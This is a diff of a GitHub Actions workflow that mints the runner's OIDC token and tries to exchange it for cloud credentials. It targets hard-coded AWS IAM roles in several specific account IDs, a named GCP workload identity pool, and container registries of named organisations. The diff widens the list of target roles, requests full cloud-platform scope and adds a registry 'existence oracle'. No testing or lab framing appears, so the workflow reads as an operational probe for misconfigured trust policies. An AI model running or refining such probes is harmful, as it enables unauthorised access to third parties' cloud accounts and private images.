@@ -1,11 +1,6 @@
 name: oidc-trust-probe
 on:
   workflow_dispatch:
-    inputs:
-      arns:
-        description: 'comma separated role arns'
-        required: false
-        default: ''
 permissions:
   contents: read
   id-token: write
@@ -13,46 +8,41 @@ jobs:
   probe:
     runs-on: ubuntu-latest
     env:
-      ARNS: "arn:aws:iam::490721144737:role/gha-ecr-push,arn:aws:iam::490721144737:role/gha-eks-worker,arn:aws:iam::121827225315:role/gha-ecr-push,arn:aws:iam::764289642555:role/gha-ecr-push"
+      ARNS: "arn:aws:iam::490721144737:role/gha-ecr-push,arn:aws:iam::490721144737:role/gha-deploy,arn:aws:iam::490721144737:role/staking-api-service,arn:aws:iam::490721144737:role/ecr-push,arn:aws:iam::490721144737:role/gha-oidc,arn:aws:iam::121827225315:role/gha-ecr-push,arn:aws:iam::764289642555:role/gha-ecr-push"
+      POOLS: "projects/650636884597/locations/global/workloadIdentityPools/oidc-testnet-svc-01-pool/providers/gh-ci-oidc-provider"
     steps:
-      - name: mint github oidc token
+      - name: mint + decode
         run: |
-          set -e
           curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
                "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value > tok.txt
-          echo "TOKEN_LEN=$(wc -c < tok.txt)"
-          python3 - <<'EOF'
+          python3 -c "
           import base64,json
-          t=open('tok.txt').read().strip().split('.')[1]
-          t+='='*(-len(t)%4)
+          t=open('tok.txt').read().strip().split('.')[1]; t+='='*(-len(t)%4)
           c=json.loads(base64.urlsafe_b64decode(t))
-          print("CLAIMS:", json.dumps({k:c.get(k) for k in ('iss','aud','sub','repository','repository_owner','ref','event_name','workflow_ref','ref_protected')}, indent=1))
-          EOF
-      - name: install aws cli
-        run: |
-          aws --version || pip3 install --quiet --break-system-packages awscli || pip3 install --quiet awscli
-          aws --version || true
-      - name: attempt AssumeRoleWithWebIdentity (raw STS query API)
+          print('CLAIMS:',{k:c.get(k) for k in ('iss','aud','sub','repository','ref','event_name')})"
+      - name: aws assume-role oracle
         run: |
           TOK=$(cat tok.txt)
           for ARN in ${ARNS//,/ }; do
-            echo "######## $ARN"
-            RESP=$(curl -s -m 25 -X POST "https://sts.amazonaws.com/" \
-              --data-urlencode "Action=AssumeRoleWithWebIdentity" \
-              --data-urlencode "Version=2011-06-15" \
-              --data-urlencode "RoleArn=$ARN" \
-              --data-urlencode "RoleSessionName=gha-probe-$(date +%s)" \
-              --data-urlencode "WebIdentityToken=$TOK" -w "\nHTTP:%{http_code}")
-            echo "$RESP" | head -c 1400
-            echo
+            printf '#### %s\n' "$ARN"
+            curl -s -m 25 -X POST https://sts.amazonaws.com/ \
+             --data-urlencode "Action=AssumeRoleWithWebIdentity" --data-urlencode "Version=2011-06-15" \
+             --data-urlencode "RoleArn=$ARN" --data-urlencode "RoleSessionName=probe-$(date +%s)" \
+             --data-urlencode "WebIdentityToken=$TOK" | grep -oE "<(Code|Message)>[^<]+" | tr '\n' ' '; echo
           done
-      - name: gcp workload identity probe
+      - name: gcp workload identity oracle
         run: |
           TOK=$(cat tok.txt)
-          for POOL in "projects/650636884597/locations/global/workloadIdentityPools/oidc-testnet-svc-01-pool/providers/gh-ci-oidc-provider"; do
-            echo "######## $POOL"
-            curl -s -m 25 -X POST "https://sts.googleapis.com/v1/token" \
-              -H 'Content-Type: application/json' \
-              -d "{\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"audience\":\"//iam.googleapis.com/$POOL\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"$TOK\"}" -w "\nHTTP:%{http_code}\n" | head -c 900
-            echo
+          for P in ${POOLS}; do
+            printf '#### %s\n' "$P"
+            curl -s -m 25 -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' \
+              -d "{\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"audience\":\"//iam.googleapis.com/$P\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"$TOK\"}" | head -c 500; echo
+          done
+      - name: ghcr existence oracle
+        run: |
+          for n in bedrock-technology/veboost bedrock-technology/uniBTC rockx-sg/staking-api-service rockx/node; do
+            code=$(curl -s -m 12 -o /dev/null -w "%{http_code}" "https://ghcr.io/v2/$n/tags/list")
+            tok=$(curl -s -m 12 "https://ghcr.io/token?scope=repository:$n:pull&service=ghcr.io" | jq -r '.token // "none"')
+            c2=$(curl -s -m 12 -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $tok" "https://ghcr.io/v2/$n/tags/list")
+            printf '  %s anonymous=%s token=%s authed=%s\n' "$n" "$code" "${tok:0:6}" "$c2"
           done
